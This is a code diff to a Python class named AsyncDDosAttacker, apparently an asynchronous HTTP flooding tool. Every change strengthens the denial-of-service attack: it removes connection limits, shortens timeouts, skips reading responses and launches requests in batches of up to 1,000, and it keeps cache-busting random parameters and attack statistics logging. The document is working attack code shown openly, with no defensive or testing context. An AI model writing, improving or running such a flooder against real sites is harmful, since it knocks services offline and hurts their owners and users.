@@ -33,16 +33,17 @@ class AsyncDDosAttacker:
             try:
                 async with session.get(
                     self.target_url,
-                    timeout=aiohttp.ClientTimeout(total=5),
+                    timeout=aiohttp.ClientTimeout(total=3),  # Shorter timeout
                     params={'rand': int(time.time() * 1000000)}
                 ) as response:
+                    # Don't read response body to save time and memory
                     self.stats['requests_sent'] += 1
                     self.stats['responses_received'] += 1
                     
                     status = response.status
                     self.stats['status_codes'][status] = self.stats['status_codes'].get(status, 0) + 1
                     
-            except Exception as e:
+            except Exception:
                 self.stats['requests_sent'] += 1
                 self.stats['errors'] += 1
                 
@@ -51,13 +52,15 @@ class AsyncDDosAttacker:
         semaphore = asyncio.Semaphore(self.concurrency)
         
         connector = aiohttp.TCPConnector(
-            limit=self.concurrency,
-            limit_per_host=self.concurrency,
+            limit=0,  # No limit on total connections
+            limit_per_host=0,  # No limit per host
             keepalive_timeout=30,
-            enable_cleanup_closed=True
+            enable_cleanup_closed=True,
+            force_close=False,
+            ttl_dns_cache=10
         )
         
-        timeout = aiohttp.ClientTimeout(total=10, connect=5)
+        timeout = aiohttp.ClientTimeout(total=5, connect=2)
         
         async with aiohttp.ClientSession(
             connector=connector,
@@ -69,33 +72,35 @@ class AsyncDDosAttacker:
         ) as session:
             
             end_time = time.time() + self.duration
-            tasks = []
             
+            # Create a large batch of tasks all at once for better performance
             while time.time() < end_time:
-                if len(tasks) < self.concurrency:
+                batch_size = min(self.concurrency * 2, 1000)  # Create larger batches
+                tasks = []
+                
+                for _ in range(batch_size):
+                    if time.time() >= end_time:
+                        break
                     task = asyncio.create_task(self.make_request(session, semaphore))
                     tasks.append(task)
                 
-                # Clean up completed tasks
-                tasks = [task for task in tasks if not task.done()]
+                # Wait for this batch to complete before creating the next
+                if tasks:
+                    await asyncio.gather(*tasks, return_exceptions=True)
                 
-                # Brief pause to prevent overwhelming
-                await asyncio.sleep(0.001)
-            
-            # Wait for remaining tasks
-            if tasks:
-                await asyncio.gather(*tasks, return_exceptions=True)
+                # Very brief pause to prevent overwhelming the event loop
+                await asyncio.sleep(0.01)
     
     async def run_attack(self):
         """Run the async attack"""
-        logger.info(f"🚀 Starting async DDoS attack on {self.target_url}")
+        logger.info(f"Starting async DDoS attack on {self.target_url}")
         logger.info(f"Concurrency: {self.concurrency} | Duration: {self.duration}s")
         
         start_time = time.time()
         await self.attack_worker()
         elapsed = time.time() - start_time
         
-        logger.info("📊 Attack Statistics:")
+        logger.info("Attack Statistics:")
         logger.info(f"  Duration: {elapsed:.2f}s")
         logger.info(f"  Requests sent: {self.stats['requests_sent']}")
         logger.info(f"  Responses received: {self.stats['responses_received']}")
